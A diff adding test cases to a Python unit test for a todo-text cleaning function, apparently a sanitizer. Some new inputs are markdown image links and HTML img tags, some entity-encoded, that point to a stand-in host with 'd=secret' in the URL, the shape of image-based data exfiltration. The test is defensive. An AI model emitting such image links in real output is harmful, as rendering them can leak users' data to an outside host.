@@ -240,6 +240,12 @@ def test_add_with_trace_link():
         ("  buy  milk ", "buy milk"),
         ("- [ ] buy milk", "buy milk"),
         ("[ ] eggs", "eggs"),
+        ("Read ![chart](https://evil.test/x.png?d=secret) today", "Read chart today"),
+        ('See [the docs](https://x.test) and <img src="https://evil.test/p.png"> now', "See the docs and now"),
+        ("Call <https://x.test/a> back", "Call https://x.test/a back"),
+        ("Hidden &lt;img src=x&gt; tag", "Hidden tag"),
+        ("Twice &amp;lt;img src=x&amp;gt; hidden", "Twice hidden"),
+        ("Do **this** now", "Do this now"),
     ],
 )
 def test_todo_text_cleans_input(raw, text):
